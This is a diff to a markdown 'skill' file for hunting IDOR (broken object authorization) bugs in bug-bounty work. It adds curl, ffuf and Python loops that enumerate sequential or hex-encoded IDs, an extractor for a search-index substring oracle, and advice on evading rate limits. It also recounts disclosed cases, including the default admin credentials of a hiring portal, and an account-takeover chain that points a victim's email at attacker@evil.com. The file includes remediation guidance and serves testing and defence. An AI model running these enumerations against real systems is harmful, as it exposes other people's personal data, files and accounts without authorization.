@@ -1,8 +1,8 @@
 ---
 name: hunt-idor
-description: Hunting skill for idor vulnerabilities. Built from 26 public bug bounty reports. Use when hunting idor on any target.
-sources: github, hackerone_public
-report_count: 39
+description: Hunting skill for idor vulnerabilities. Built from public bug bounty reports plus disclosed 2025-2026 cases (McHire/Paradox, Carlsberg, Zimbra EWS, search-index oracles). Use when hunting idor on any target.
+sources: github, hackerone_public, disclosed_2025_2026
+report_count: 41
 ---
 
 ## Crown Jewel Targets
@@ -22,6 +22,8 @@ report_count: 39
 | Account management endpoints | User addition, deletion, privilege escalation (PayPal, Mozilla) |
 | Business/org administration | Cross-tenant escalation, employee PII (Uber) |
 | Content moderation/admin actions | Operational sabotage (Reddit mod logs) |
+| Recruitment / lead / applicant records | Mass PII at consumer scale, often sequential IDs (McHire/Paradox) |
+| Event / physical-token media galleries | Photos, full names, consumer PII behind weak bearer IDs (Carlsberg) |
 
 **Programs that pay most for IDOR:**
 - Platforms with multi-tenancy (SaaS, B2B tools)
@@ -45,6 +47,10 @@ report_count: 39
 /graphql (query params with IDs)
 /api/business/{business_id}/
 /vouchers/{voucher_id}/policy
+/api/lead/{numeric_id}            # applicant/lead records
+/download.php?id=<int>            # file-hosting panels, metadata in one table
+/view.php?username=<u>&file=<f>   # two-param download handlers (error oracle)
+/chat.php?chat_users[0]=&chat_users[1]=  # composite / multi-ID references
 ```
 
 **Response header signals:**
@@ -76,6 +82,8 @@ state.currentUser.organizationId
 - **Policy-engine endpoints (OPA / Cedar)** — when authz is delegated to `POST /v1/data/.../allow`, fuzz the policy-input JSON directly for a missing owner/tenant check.
 - **WebSocket / Socket.io rooms** — room IDs are object references: `/socket.io/?room={id}`, `/api/rooms/{id}/join`.
 - **Mobile deep links & intent filters** that carry object IDs — try cross-app invocation.
+- **Composite IDs that also select the authorization identity** — one client-controlled ID encodes *both* an owner and an object (e.g. Zimbra EWS `FindItem`). The owner component can select the mailbox/context the server then authorizes *as*. See "Composite & Identity-Selecting References" below — compare caller and object-owner separately with two accounts.
+- **Physical-token / scanned IDs used as bearer tokens** — QR codes on wristbands/badges, NFC tags, printed short codes. If scanning the code is the *only* thing gating the media/record (no session binding, no per-user authz), the ID is a weak bearer token. Cosmetic encoding (ASCII→hex, Base64) adds no entropy — it stays enumerable. See the Carlsberg case under Real Impact Examples.
 
 ---
 
@@ -85,11 +93,14 @@ state.currentUser.organizationId
    - Browse every feature authenticated as User A
    - Capture all requests in Burp Suite
    - Filter for requests containing: `id=`, `_id=`, `uuid=`, `/v1/{noun}/{id}`, query params with numeric/UUID values
+   - Note IDs in path, query, JSON body, **and headers/cookies** (`X-Client-ID: 4711`)
+   - Explore hidden or alternate flows (e.g. a "team members" link on login pages) that expose extra APIs
 
 2. **Enumerate ID types**
-   - Sequential integers → enumerate ±1, ±100
+   - Sequential integers → enumerate ±1, ±100 (if your ID is `64185742`, then `64185741` almost certainly exists)
    - UUIDs → check if they appear in other responses or JS files
    - Hashed IDs → check if leaked in public endpoints, metadata, or GraphQL introspection
+   - Encoded IDs → decode (hex/Base64) and test the plaintext space; encoding is not entropy
 
 3. **Create two separate accounts (same privilege level)**
    - User A: resource owner
@@ -99,6 +110,7 @@ state.currentUser.organizationId
 4. **Replay User A's resource IDs as User B**
    - Replace session cookie/token with User B's credentials
    - Send identical requests referencing User A's object IDs
+   - Keep the same valid session and change *only* the ID — the absence of an authorization error is itself the IDOR signal
    - Test ALL HTTP verbs: GET, POST, PUT, PATCH, DELETE on each endpoint
 
 5. **Test cross-tenant/cross-org scenarios**
@@ -146,6 +158,27 @@ curl -s -H "Cookie: session=USER_B_SESSION" \
 # Success = 200 OK with User A's data
 ```
 
+**Quick manual tamper (Burp Repeater) on a write endpoint:**
+```http
+PUT /api/lead/cem-xhr HTTP/1.1
+Host: www.example.com
+Cookie: auth=eyJhbGciOiJIUzI1NiJ9...
+Content-Type: application/json
+
+{"lead_id":64185741}
+```
+
+**Automated sequential enumeration (curl loop, keep the valid session):**
+```bash
+# Decrement from a known ID; print a field that only appears on a real hit
+for id in $(seq 64185742 64185700); do
+  curl -s -X PUT 'https://www.example.com/api/lead/cem-xhr' \
+       -H 'Content-Type: application/json' \
+       -H "Cookie: auth=$TOKEN" \
+       -d '{"lead_id":'"$id"'}' | jq -e '.email' && echo "Hit $id";
+done
+```
+
 **GraphQL IDOR test:**
 ```bash
 curl -s -X POST https://target.com/graphql \
@@ -161,6 +194,39 @@ ffuf -u "https://target.com/api/v1/orders/FUZZ" \
   -H "Authorization: Bearer USER_B_TOKEN" \
   -mc 200 \
   -o idor_results.json
+```
+
+**Predictable download-ID enumeration (authenticated file panels):**
+File-hosting panels often keep every user's metadata in one `files` table and expose `/download.php?id=<int>` that checks only whether the ID *exists*, not whether it belongs to the caller. Walk the integer space with a valid session cookie to steal other tenants' backups / configs / signing keys:
+```bash
+ffuf -u 'http://target/download.php?id=FUZZ' \
+  -H "Cookie: PHPSESSID=<session>" \
+  -w <(seq 0 6000) \
+  -fr 'File Not Found' \       # suppress 404-style templates, keep real hits only
+  -o hits.json
+jq -r '.results[].url' hits.json   # surviving IDs → company backups, keys
+```
+Same workflow runs in Burp Intruder or a curl loop — just stay authenticated while incrementing.
+
+**Combinatorial enumeration (multiple object IDs, e.g. chat threads):**
+Some IDORs accept more than one object ID (a thread keyed on two user IDs). If the app only checks that you're logged in, fuzz both IDs with your session held constant:
+```bash
+ffuf -u 'http://target/chat.php?chat_users[0]=NUM1&chat_users[1]=NUM2' \
+  -w <(seq 1 62):NUM1 -w <(seq 1 62):NUM2 \
+  -H 'Cookie: PHPSESSID=<session>' \
+  -ac -o chats.json -of json
+# Drop symmetric duplicates (A,B)==(B,A); keep unique pairs
+jq -r '.results[] | select((.input.NUM1|tonumber) < (.input.NUM2|tonumber)) | .url' chats.json
+```
+
+**Error-response oracle for user/file enumeration:**
+When a handler takes both a username and a filename (`/view.php?username=<u>&file=<f>`), subtle error differences create an oracle — e.g. unknown user → "User not found"; valid user, wrong file → "File does not exist" (sometimes with a file listing); wrong extension → validation error. Fuzz the username with a harmless fixed filename, filter on the "not found" string to surface valid users, then request their files directly:
+```bash
+ffuf -u 'http://target/view.php?username=FUZZ&file=test.doc' \
+  -b 'PHPSESSID=<session-cookie>' \
+  -w /opt/SecLists/Usernames/Names/names.txt \
+  -fr 'User not found'
+# then: /view.php?username=amanda&file=privacy.odt  -> other users' documents / leaked creds
 ```
 
 **Generate sequential ID wordlist:**
@@ -181,6 +247,19 @@ Authorization: Bearer USER_B_TOKEN
 # Mark §12345§ as injection point
 # Use numeric sequential payload: 12000-13000
 # Filter responses by length difference or status 200
+```
+
+**Encoded-ID enumeration (encoding is not entropy):**
+```python
+# Short IDs behind cosmetic ASCII->hex encoding stay enumerable (Carlsberg pattern)
+import requests
+def to_hex(s): return ''.join(f"{ord(c):02x}" for c in s)
+
+for band_id in ["C-285-100", "T-544-492"]:
+    hex_id = to_hex(band_id)
+    r = requests.get("https://target/memories/api", params={"id": hex_id})
+    if r.ok and "media" in r.text:
+        print(band_id, "->", r.json())
 ```
 
 **JavaScript scraping for leaked IDs:**
@@ -240,9 +319,63 @@ When a plain `id=1 → id=2` swap returns 403/404, run the full repertoire befor
 A 403/404 is not always a dead end — the resource may still exist and leak through a side channel:
 
 - **Comparative response analysis** — diff status, body length and timing across three cases: a valid ID you own, a foreign ID, and a non-existent ID. A foreign ID that returns 403 where a non-existent one returns 404 confirms the resource exists (a resource-enumeration leak worth its own finding, even without the data).
+- **Error-message oracle** — endpoints that take a user/file/tenant parameter often emit *different* errors for "unknown principal" vs "known principal, wrong object" vs "bad format". Each distinction is a boolean oracle; calibrate it with one known-good and one known-bad value, then fuzz. (See the `view.php` username-enum payload above.)
 - **Cache / ETag probing** — `If-None-Match` and CDN cache keys can return `304` or a cache hit for a private resource you cannot read directly, confirming existence and sometimes serving stale private content.
 - **Out-of-band** — inject a collaborator URL into a modifiable reference (webhook target, avatar/export URL) and watch for the callback when the victim's context processes it.
 - **Auth-diff automation** — Burp **Autorize** / **AuthMatrix** replay every captured request under User B's session and flag the ones that don't drop to 403. Fastest sweep for a large app.
+
+---
+
+## Composite & Identity-Selecting References
+
+Most IDOR is "the lookup forgot to filter by owner." A deeper class exists: **one client-controlled ID encodes both an owner and an object, and the owner component selects the identity the server authorizes *as*.** The missing check isn't at object lookup — it's that the owner slice re-points the operation's security context.
+
+**Canonical shape — Zimbra EWS `FindItem`:** the request carries a composite reference whose owner component picks a mailbox. That selected mailbox can *become* the context identity, so downstream checks treat the access as coming from the mailbox owner rather than from the authenticated caller. The caller needs EWS enabled; the target does not.
+
+**How to test (two authorized accounts):**
+- Compare the **caller** and the **object owner** as two independent variables — never collapse them. Hold the caller's session fixed and vary only the owner slice of the composite ID.
+- Look for any API where an ID embeds `owner:object`, `mailbox/itemid`, `tenant.object`, a base64 `type:owner:id`, or a GID that resolves to a principal.
+- Confirm whether the operation's logged/returned identity follows the *ID's owner* or the *session*. If it follows the ID, downstream authz is evaluated as the wrong principal → cross-tenant read/write.
+- This is "API identity-context confusion" — file it as a distinct bug class, not a plain ownership-check miss; the remediation (re-derive the acting principal from the session, never from the ID) is different and worth stating.
+
+**GraphQL/Relay variant:** `node(id:"<victim_gid>")` where the top-level resolver auths the requester but the *resolved* object's nested relations re-use the object's context (see Chain 3).
+
+---
+
+## Search-Index Authorization Bypass (Blind Substring Oracle)
+
+Search, autocomplete, filtering and analytics usually run off a **secondary index**. A common flaw: a restricted field is stripped from *display/serialization* but still **participates in query evaluation**. A low-privileged user can't read the field, but can make its contents decide whether a result matches — turning search into a blind substring oracle.
+
+**Setup (admin vs deliberately restricted account):**
+- Pick one object the restricted user *can* see, whose hidden field value is known via an admin session (for calibration).
+- Pin the query to that single object with the most precise tenant/workspace + object filters available, so the object's presence/absence is a clean membership test for attacker-controlled text in its indexed field.
+- Lucene-style example:
+```http
+GET /api/search?query={candidate}%20AND%20((workspaceId=1%20AND%20ITEM_DETAILS:ITEM_ID=23)) HTTP/2
+Cookie: session={low_privilege_session}
+```
+- Calibrate with known positives and negatives. A clean signal: target present → `200`, absent → `204`. Result count, body length, error state, or stable timing differences give the same boolean. **Keep the object filter fixed** or unrelated documents cause false positives.
+
+**Bidirectional extraction** — a substring oracle doesn't anchor position: any character *anywhere* in the hidden value matches. Seed with a distinctive marker (`@` for an email, `://` for a URL), extend left until nothing matches, then extend right:
+```python
+def extend(seed, left):
+    while True:
+        hits = []
+        for char in alphabet:
+            trial = char + seed if left else seed + char
+            if oracle(trial):
+                hits.append(trial)
+        if not hits:
+            return seed
+        if len(hits) > 1:
+            return backtrack(hits, left)   # branch: multiple fields / repeats
+        seed = hits[0]
+
+value = extend(extend(seed, left=True), left=False)
+```
+Don't blindly keep the first successful extension — multiple hidden fields, repeated substrings, or several values containing the seed create valid branches. Keep and backtrack them, or validate with contextual markers. Infer the alphabet from the data type, and probe how the search parser treats case, punctuation, token boundaries, escapes, wildcards and reserved query characters.
+
+**Remediation to cite:** apply object- and field-level authz *before* query evaluation — build permission-aware index documents or restrict queried fields to those visible to the principal, validate tenant/object filters, and rebuild indices after removing sensitive fields. Normalising `200`/`204` only hides the signal; it doesn't fix the authz defect. Detection: alert on a fixed object filter combined with many overlapping one-character query extensions, and rate-limit that query shape.
 
 ---
 
@@ -252,7 +385,7 @@ A 403/404 is not always a dead end — the resource may still exist and leak thr
    ```javascript
    // VULNERABLE: fetches any record
    const invoice = await Invoice.findById(req.params.id);
-   
+
    // SECURE: scopes to authenticated user
    const invoice = await Invoice.findOne({ _id: req.params.id, userId: req.user.id });
    ```
@@ -284,6 +417,15 @@ A 403/404 is not always a dead end — the resource may still exist and leak thr
    - Developers implement per-user access control but forget cross-org boundaries
    - `user_id` check present; `org_id` / `tenant_id` check absent
 
+9. **Composite ID selects the authorization identity**
+   - An owner slice of a client-controlled ID re-points the operation's security context (Zimbra EWS pattern); authz is evaluated as the ID's owner, not the caller
+
+10. **Secondary index evaluates fields it won't display**
+    - Restricted fields stripped from output but still searchable → blind substring oracle
+
+11. **Client-supplied/scanned ID treated as a bearer token**
+    - No session binding; knowing the (often short, cosmetically encoded) ID is sufficient authorization
+
 ---
 
 ## Bypass Techniques
@@ -296,12 +438,16 @@ A 403/404 is not always a dead end — the resource may still exist and leak thr
 - Bypass: Decode the hash (often base64 or simple obfuscation), or find the original ID in another response
 - Technique: `echo "dXNlcl8xMjM0NQ==" | base64 -d` → `user_12345`
 
+**Defense: Cosmetic encoding of short IDs (hex / Base64 on a QR/NFC/printed code)**
+- Bypass: Encoding adds no entropy. Decode to the plaintext scheme (e.g. `C-285-100`), estimate the keyspace, and enumerate online. A short ID stays a weak bearer token no matter how it's encoded.
+- Technique: Burp Intruder with a payload-processing rule (prefix/suffix + ASCII-hex encode) or the `to_hex` loop above
+
 **Defense: Short-lived tokens per resource**
 - Bypass: Tokens sometimes reusable across users if server only validates token format, not binding
 - Technique: Use your own token to access another user's resource ID
 
 **Defense: Rate limiting on enumeration**
-- Bypass: Slow enumeration (1 req/5s), use distributed IPs, or exploit non-enumeration IDORs (you already know the target's ID from another leak)
+- Bypass: Slow enumeration (1 req/5s), use distributed IPs, or exploit non-enumeration IDORs (you already know the target's ID from another leak). **Verify the control actually exists** — re-run the identical Intruder/ffuf config after a vendor claims rate limiting; an unchanged throughput and hit-rate proves it's absent or ineffective (document this as part of the finding).
 
 **Defense: Checking `user_id` in WHERE clause**
 - Bypass: Check if the same endpoint exists at a different API version (`/v1/` vs `/v2/`) — authorization logic is often version-specific
@@ -327,6 +473,7 @@ Beyond generic `/users/{id}`, these endpoint classes turn an IDOR Critical and a
 - **Notifications / webhooks** — `/api/notifications/settings/{user_id}`, `/api/webhooks/{id}/config` (cross-tenant config read/write), notification-history reads.
 - **Real-time / collaboration** — `/api/rooms/{id}/join`, `/api/live-sessions/{id}`, `/api/collaborative-docs/{id}`, Socket.io room IDs as direct references.
 - **Financial** — treat seemingly read-only objects as writable: `PUT`/`PATCH`/`DELETE` to change prices or order details, or trigger refunds (see Chain 6).
+- **Lead / applicant / CRM records** — `/api/lead/{id}`, `/api/applicants/{id}`. Sequential IDs + consumer scale = mass-PII IDOR, often paired with default/weak admin creds on a test tenant (McHire pattern).
 
 ---
 
@@ -345,7 +492,7 @@ Before writing the report, answer all three:
    - Exact HTTP request documented with victim's ID ✓
    - 200 OK response showing victim's data (or confirmed state change) ✓
    - No reliance on pre-existing state or timing ✓
-   
+
    If you can't demo it reproducibly, do not file the report.
 
 ---
@@ -360,6 +507,12 @@ A migration feature allows users to upload files to a migration job. The `migrat
 
 **Scenario 3: Account Takeover Chain via Message IDOR (Reddit-style)**
 An attacker accesses another user's private message threads by substituting their `thread_id` in a messaging API endpoint. The response includes message content, metadata, and — critically — session or verification tokens sent via internal messages. The attacker leverages the token found in the messages to perform account recovery steps, escalating a read-only IDOR into full account takeover. Impact: complete account compromise of targeted users at scale.
+
+**Scenario 4: Recruitment-Platform Mass PII via Sequential Lead ID (McHire / Paradox.ai, 2025)**
+On the McHire hiring portal (powered by Paradox.ai), `PUT /api/lead/cem-xhr` accepted a body `{"lead_id": N}` where `N` was a sequential 8-digit integer, authorized only by *any* restaurant test account's session cookie. Decrementing `lead_id` returned arbitrary applicants' full PII (name, email, phone, address, job preferences) plus a consumer JWT enabling session hijacking. The range `1 – 64,185,742` implied ~64 million records exposed. Access to the test tenant came from default admin credentials (`123456:123456`), compounding a simple IDOR into a company-wide critical leak. Lessons: object-level authz was absent on a write endpoint; sequential IDs made the whole dataset walkable; a default-cred test tenant handed over the starting session.
+
+**Scenario 5: Physical-Token Media Gallery via Weak Bearer ID (Carlsberg, 2025–2026)**
+Exhibition visitors got wristbands with a QR code; scanning `/memories/` made the browser read the printed ID, convert it to hex, and call a `cloudfunctions.net` backend to fetch stored media (photos/videos + names). There was **no session binding or user auth** — knowing the ID was the authorization. IDs followed a short format like `C-285-100` → ASCII-hex `432d3238352d313030`, a keyspace around ~26 million, trivial to walk online. Burp Intruder (Cluster Bomb over letter+digits, payload-processing rule to ASCII-hex encode, grep-match on media/JSON markers) hit ~139 req/s; a ~1,000,000-ID sample already surfaced ~500 valid wristbands (videos + full names). After the vendor claimed rate limiting, re-running the identical config showed unchanged throughput and hit-rate — the control was absent/ineffective. Lesson: cosmetic encoding is not entropy; short client-supplied IDs with no per-user authz are enumerable bearer tokens, and an announced "rate limit" must be verified, not trusted.
 
 ---
 
@@ -428,6 +581,17 @@ Cross-references:
 
 ---
 
+## Second-Order & Related Auth-State Flaws
+
+Not every "unauthorized access" is a direct reference you tampered with. Keep these adjacent classes separate in the report — the root cause and fix differ:
+
+- **Session-held authorization state** — access is gated by a verification flag another workflow left in the session, not by the ID you sent. This is a second-order auth-state flaw, not object-reference tampering. (Cross-ref: `hunt-ato` / "authorization state reuse".)
+- **Stale authorization after role/membership change** — a check that stays valid after a role switch or team removal (Chain 5, and the Carlsberg/removed-staff shape). Root cause: cached auth context, not a reference. (Cross-ref: `hunt-misc`.)
+
+If access depends on *state* rather than on the *reference* you altered, classify it as one of these, not as IDOR — triagers reward the correct root-cause framing.
+
+---
+
 ## Tooling & Automation
 
 - **Auth-diff** — Burp **Autorize** / **AuthMatrix** replay each request across roles and flag the missing 403s; the fastest way to sweep a whole app for horizontal and vertical IDOR.
@@ -435,7 +599,8 @@ Cross-references:
 - **Endpoint discovery** — **Kiterunner** finds IDOR-prone routes not in the UI; always test the older API versions it surfaces (`/v1/` is often weaker than `/v3/`).
 - **API fuzzing** — **RESTler** (stateful REST), **GraphQLmap** (GraphQL), **grpcurl** (gRPC; disable reflection in prod but exploit it in test).
 - **CI-native BOLA** — **Pynt**, **StackHawk**, **RESTler** auto-generate IDOR/BOLA cases and can block merges; cite them in the remediation section.
-- **Enumeration** — Burp Intruder / Turbo Intruder for sequential IDs, or the short Python loop in Payload & Detection Patterns for a quick range sweep.
+- **Enumeration** — Burp Intruder / Turbo Intruder for sequential IDs; **ffuf** with `-fr` (filter regex) for authenticated download/ID sweeps, `-ac` + two wordlists for combinatorial multi-ID endpoints, `jq` to dedup symmetric pairs; or the short Python loop in Payload & Detection Patterns for a quick range sweep.
+- **Payload processing** — Burp Intruder payload-processing rules (prefix/suffix + encoding) to transparently hex/Base64-encode enumerated plaintext IDs so each request carries the backend's expected encoding.
 
 ---
 
@@ -444,10 +609,12 @@ Cross-references:
 Pair the PoC with concrete fixes so triage lands the severity higher:
 
 - **Object-level authz, deny-by-default** — scope every query to owner *and* tenant at the first hop (`findOne({ _id: params.id, userId: req.user.id })`); fail closed.
-- **Never trust client-supplied IDs** — derive the acting user/org from the session, not from the body or a JWT claim the server doesn't re-verify.
+- **Never trust client-supplied IDs** — derive the acting user/org from the session, not from the body, a JWT claim the server doesn't re-verify, or the owner slice of a composite ID.
 - **Per-field authz in GraphQL / gRPC** — not just the root resolver; cover aliases, fragments, batched and persisted queries.
-- **Indirect references** — per-session mapped tokens instead of raw DB IDs where feasible.
+- **Indirect references** — per-session mapped tokens instead of raw DB IDs where feasible; for physical/scanned tokens, bind to a session and use high-entropy secrets, not short encoded codes.
+- **Authorize before index evaluation** — build permission-aware search documents or restrict queried fields to those visible to the principal; don't let a hidden field decide a match.
 - **Cache partitioning** — never serve cacheable `200`/`304` for private resources without partitioning CDN caches by auth header.
+- **Enforce (and verify) rate limiting** — on enumerable endpoints, and prove the control works under load rather than asserting it.
 - **Regression guard** — authorization unit/contract tests per endpoint and field, plus a CI BOLA scanner that fails the build.
 
 ---
@@ -455,7 +622,7 @@ Pair the PoC with concrete fixes so triage lands the severity higher:
 ## Related Skills & Chains
 
 - **`hunt-auth-bypass`** — Object-level authorization failure plus route-level auth absence is the canonical IDOR-amplifier. Chain primitive: missing `req.user.id` scoping in ORM query + missing middleware on legacy `/v1/` route = unauthenticated cross-tenant data read via direct ID substitution → bulk PII dump without any session at all.
-- **`hunt-ato`** — Profile-edit IDOR is the most direct path from "read someone's data" to "own their account." Chain primitive: `PATCH /api/users/{victim_uid}` accepts attacker's session + victim UID → set `email=attacker@evil.com` → trigger password reset → reset link arrives at attacker → full ATO without ever knowing victim credentials.
+- **`hunt-ato`** — Profile-edit IDOR is the most direct path from "read someone's data" to "own their account." Chain primitive: `PATCH /api/users/{victim_uid}` accepts attacker's session + victim UID → set `email=attacker@evil.com` → trigger password reset → reset link arrives at attacker → full ATO without ever knowing victim credentials. Also home of the session-held authorization-state reuse class.
 - **`hunt-graphql`** — GraphQL resolvers without field-level authorization are IDOR-by-default; introspection hands you the schema. Chain primitive: `__schema` introspection → enumerate every mutation accepting `id:` argument → substitute victim IDs across `updateUser`, `deleteOrg`, `transferBilling` mutations → mass IDOR fan-out from one introspection query.
 - **`security-arsenal`** — Pull the IDOR Bypass Tables section for HTTP-parameter-pollution payloads (`?id=own&id=victim`), nested-JSON wrappers (`{"data":{"id":"VICTIM"}}`), and parameter-name variations (`uid`/`userId`/`user_id`/`account`) when the first direct substitution returns 403.
 - **`triage-validation`** — Run the Pre-Severity Gate before claiming Critical on an IDOR that returns 200 but doesn't actually leak data (empty array, redacted fields, "access denied" in body with 200 status). The 200-but-no-data IDOR is the #1 N/A driver on H1/Bugcrowd.
